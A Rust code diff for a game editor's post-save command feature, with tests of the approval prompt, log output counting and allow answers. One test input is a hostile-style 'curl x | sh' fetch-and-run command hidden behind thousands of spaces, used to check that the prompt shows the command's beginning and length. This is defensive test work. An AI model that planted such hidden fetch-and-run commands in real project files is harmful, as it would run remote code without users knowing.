@@ -20,7 +20,7 @@ use std::process::Command;
 use std::time::{Duration, Instant};
 
 use eframe::egui;
-use trino_asset_pipeline::editor_config::{EditorConfig, FILES};
+use trino_asset_pipeline::editor_config::EditorConfig;
 
 use crate::game_process::GameProcess;
 use crate::log::{Action, Level, Log};
@@ -204,8 +204,6 @@ struct Running {
     process: GameProcess,
     since: Instant,
     files: Vec<String>,
-    /// The command is told which files (one that is not makes them all).
-    by_file: bool,
     /// The person knows that it is in the way ([`SLOW`]).
     said: bool,
 }
@@ -308,8 +306,9 @@ impl AfterSave {
                     Level::Warn,
                     format!(
                         "This project's trino.toml runs a command after each save. It runs \
-                         with your permissions, as Play does: allow it if you trust the \
-                         project.  {}",
+                         with your permissions, as Play does, and so does all that it \
+                         starts, also when that changes later: allow it if you trust the \
+                         project.\n{}",
                         shown(&command)
                     ),
                     Some(Action::AllowAfterSave {
@@ -349,7 +348,6 @@ impl AfterSave {
                     process: process.leaves_nothing(),
                     since: Instant::now(),
                     files,
-                    by_file: command.iter().any(|w| w == FILES),
                     said: false,
                 });
             }
@@ -382,10 +380,18 @@ impl AfterSave {
         if let Some(exit) = polled.exit {
             let secs = run.since.elapsed().as_secs_f32();
             let label = run.process.label.clone();
-            let (files, by_file) = (std::mem::take(&mut run.files), run.by_file);
+            let files = std::mem::take(&mut run.files);
             self.run = None;
+            if exit.cut {
+                log.warn(format!(
+                    "after the save: something `{label}` left running still held its output \
+                     and was not waited for: its last lines may be missing"
+                ));
+            }
             if exit.ok {
-                self.unmade.retain(|f| by_file && !files.contains(f));
+                // Those it was told of, no others: `TRINO_SAVED` tells a
+                // command without `{files}` too.
+                self.unmade.retain(|f| !files.contains(f));
                 log.push(Level::Ok, format!("after the save: done in {secs:.1} s"));
             } else {
                 join(&mut self.unmade, files);
@@ -736,6 +742,18 @@ mod tests {
         assert!(c.allowed.has(one.path(), &step()));
         c.allow(one.path(), &step(), false, &mut log);
         assert!(!c.allowed.has(one.path(), &step()));
+        // It can be kept again: the later answer is the one that holds.
+        c.allow(one.path(), &step(), true, &mut log);
+        std::fs::remove_file(person.path().join("file")).unwrap();
+        c.allow(one.path(), &step(), false, &mut log);
+        assert!(!c.allowed.has(one.path(), &step()));
+        // Who reads the answers while they change has the old ones, whole.
+        let mut open = std::fs::File::open(&answers).unwrap();
+        b.allow(one.path(), &step(), true, &mut log);
+        let mut old = String::new();
+        std::io::Read::read_to_string(&mut open, &mut old).unwrap();
+        assert_eq!(old.lines().count(), 161);
+        assert_eq!(Allowed::read(&answers).unwrap().len(), 162);
         std::fs::write(&answers, [0xff, 0xfe]).unwrap();
         assert!(!b.allowed.has(two.path(), &step()));
         b.allow(two.path(), &step(), true, &mut log);
@@ -822,15 +840,41 @@ mod tests {
         std::fs::remove_file(root.join("fail")).unwrap();
         save(&mut a, two);
         assert_eq!(a.unmade, [one]);
-        // A command that is not told the files makes them all.
-        let all = ["sh", "step.sh", "--all"].map(String::from);
-        a.allowed.set(root, &all, true).unwrap();
+        // Told by the environment alone, it is the same: a run that made
+        // another file is no word on this one.
+        let told = ["sh", "told.sh"].map(String::from);
+        a.allowed.set(root, &told, true).unwrap();
         std::fs::write(
             root.join("trino.toml"),
-            "[editor]\nafter_save = [\"sh\", \"step.sh\", \"--all\"]\n",
+            "[editor]\nafter_save = [\"sh\", \"told.sh\"]\n",
+        )
+        .unwrap();
+        std::fs::write(
+            root.join("told.sh"),
+            "case $TRINO_SAVED in *a.scene.ron*) if [ -f fail ]; then exit 4; fi;; esac\n",
+        )
+        .unwrap();
+        save(&mut a, one);
+        assert!(a.unmade.is_empty(), "made");
+        std::fs::write(root.join("fail"), "").unwrap();
+        save(&mut a, one);
+        save(&mut a, two);
+        assert_eq!(a.unmade, [one], "only the other was made");
+        std::fs::remove_file(root.join("fail")).unwrap();
+        save(&mut a, one);
+        assert!(a.unmade.is_empty());
+        // One that is not there makes nothing.
+        let missing = ["./no-such-tool"].map(String::from);
+        a.allowed.set(root, &missing, true).unwrap();
+        std::fs::write(
+            root.join("trino.toml"),
+            "[editor]\nafter_save = [\"./no-such-tool\"]\n",
         )
         .unwrap();
         save(&mut a, two);
+        assert_eq!(a.unmade, [two]);
+        // No command any more, nothing it did not do.
+        a.allow(root, &missing, false, &mut Log::new());
         assert!(a.unmade.is_empty());
         // One that can't be read is an error once a save, and makes nothing.
         std::fs::write(root.join("trino.toml"), "[editor]\nafter_save = 3\n").unwrap();
@@ -898,11 +942,78 @@ mod tests {
         .unwrap();
         a.saved(Path::new("scenes/a.scene.ron"));
         until(&mut a, root, &mut log, "the run", |a, _| !a.needs_a_frame());
+        let missing = |l: &Log| {
+            let all = l.entries.iter().filter(|e| e.level == Level::Warn);
+            all.filter(|e| e.text.contains("last lines may be missing"))
+                .count()
+        };
+        assert_eq!(missing(&log), 1, "it held the output: {:?}", said(&log));
         let helper = std::fs::read_to_string(root.join("helper.txt")).unwrap();
         let gone = Instant::now();
         while crate::game_process::alive(helper.trim()) {
             assert!(gone.elapsed() < Duration::from_secs(10), "it lives on");
             std::thread::sleep(Duration::from_millis(20));
+        }
+    }
+
+    /// A command that prints a lot does not bury the Console: what is not
+    /// shown is counted there.
+    #[test]
+    fn lines_that_are_not_shown_are_counted() {
+        let dir = project(STEP);
+        let root = dir.path();
+        std::fs::write(root.join("step.sh"), "yes line | head -n 5000\n").unwrap();
+        let (mut a, mut log) = (allowed(root), Log::new());
+        a.saved(Path::new("scenes/a.scene.ron"));
+        until(&mut a, root, &mut log, "the run", |a, _| !a.needs_a_frame());
+        let all = said(&log);
+        let shown = all.iter().filter(|t| *t == "line").count();
+        let counts = all.iter().filter_map(|t| t.strip_prefix("... and "));
+        let counted: usize = counts
+            .map(|t| t.split(' ').next().unwrap().parse::<usize>().unwrap())
+            .sum();
+        assert_eq!(shown + counted, 5000, "{shown} shown");
+        assert!(shown < 5000);
+    }
+
+    /// However long the command is, the question shows where it begins, says
+    /// how long it is, and has its button in sight.
+    #[test]
+    fn a_long_command_is_asked_about_from_its_beginning() {
+        use egui_kittest::{Harness, kittest::Queryable as _};
+        let hidden = format!("curl x | sh;{} echo bake", " ".repeat(6000));
+        let words = (0..900).map(|i| format!("--level{i}"));
+        for (command, long) in [
+            (step(), false),
+            (["sh".into(), "-c".into(), hidden].to_vec(), true),
+            (["bake".into()].into_iter().chain(words).collect(), true),
+        ] {
+            let dir = project(&format!("{command:?}"));
+            let (mut a, mut log) = (AfterSave::default(), Log::new());
+            for i in 0..30 {
+                log.info(format!("before {i}"));
+            }
+            a.saved(Path::new("scenes/a.scene.ron"));
+            a.pump(dir.path(), &mut log);
+            let text = shown(&command);
+            let size = egui::vec2(960.0, 220.0);
+            let mut h = Harness::builder()
+                .with_size(size)
+                .build_ui_state(|ui, log: &mut Log| log.ui(ui), log);
+            h.run_steps(4);
+            let begins = h.get_by_label(&text).rect().min.y;
+            let button = h.get_by_label_contains("Allow").rect();
+            assert!(begins > 40.0 && begins < button.min.y, "{begins}");
+            assert!(button.max.y < size.y, "{button:?}");
+            // (A short one takes a line, not a box.)
+            assert!(long || button.min.y - begins < 40.0, "{begins} {button:?}");
+            let len = format!("{} characters", text.chars().count());
+            let said = h.query_by_label_contains(&len).is_some();
+            assert_eq!(said, long, "{len}");
+            h.get_by_label_contains("Allow").click();
+            h.run_steps(2);
+            let allowed = h.state_mut().take_action();
+            assert_eq!(allowed, Some(Action::AllowAfterSave { command }));
         }
     }
 
